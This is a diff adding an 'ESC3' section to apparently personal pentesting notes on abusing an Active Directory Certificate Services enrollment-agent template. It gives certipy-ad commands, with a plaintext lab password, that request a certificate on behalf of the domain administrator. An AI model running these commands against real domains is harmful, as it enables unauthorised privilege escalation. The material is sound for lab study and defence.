@@ -387,3 +387,24 @@ certipy-ad req -target dc01.kitsune.local -u "ranch@kitsune.local"  -p "R@nch202
 
 
 -----------------
+
+### ESC3
+
+-----------------
+
+- ESC3 using Certificate Request Agent allows designated users to request certificates on behalf of other users, computers, or services within an enterprise Public Key Infrastructure (PKI) environment. This is commonly used in scenarios where end-users cannot request certificates themselves due to lack of access or permissions. 
+- Request a cert first for your own user-:
+
+```bash
+certipy-ad req -u 'sam.h' -p '0xB1rdWasHere!' -dc-ip 10.0.31.224 -ca Shadowgate-CA -target '10.0.31.224' -template 'Shadowgate-EnrollmentAgent' -upn 'administrator@shadowgate.local'
+```
+
+<img width="1907" height="299" alt="image" src="https://github.com/user-attachments/assets/288293d3-847b-4985-815f-5e32390a127b" />
+
+- Request on behalf of the user-:
+
+```bash
+certipy-ad req -u 'sam.h' -p '0xB1rdWasHere!' -dc-ip 10.0.31.224 -ca Shadowgate-CA -target '10.0.31.224' -template 'User' -on-behalf-of administrator -pfx sam.h.pfx
+```
+<img width="1603" height="307" alt="image" src="https://github.com/user-attachments/assets/0a8a1843-0d17-44eb-9ec2-56d6c61bd5b9" />
+
